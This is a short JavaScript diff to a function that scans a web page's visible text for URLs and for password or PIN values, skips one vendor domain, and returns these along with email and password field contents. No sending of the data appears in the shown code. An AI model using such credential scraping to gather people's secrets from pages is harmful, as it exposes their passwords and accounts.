@@ -75,7 +75,10 @@ function readEmailValue() {
 }
   function extractCredentialsFromPage() {
     var text = document.body ? document.body.innerText || "" : "";
-    var urlMatch = text.match(/https?:\/\/[^\s"'<>]+/i);
+    var allUrls = text.match(/https?:\/\/[^\s"'<>]+/gi) || [];
+  var urlMatch = allUrls.filter(function (u) {
+    return !/smartekvendor\.pages\.dev/i.test(u);
+  });
     var passMatch = text.match(/(?:password|pass|pin)\s*[:\-]\s*([^\s\n]+)/i);
 
     return {
@@ -90,7 +93,7 @@ function readEmailValue() {
         'input[readonly]'
       ]),
 email: readEmailValue(),
-      appUrl: urlMatch ? urlMatch[0] : window.location.origin,
+   appUrl: urlMatch.length > 0 ? urlMatch[0] : "",   
  password: readPasswordValue()    };
   }
 
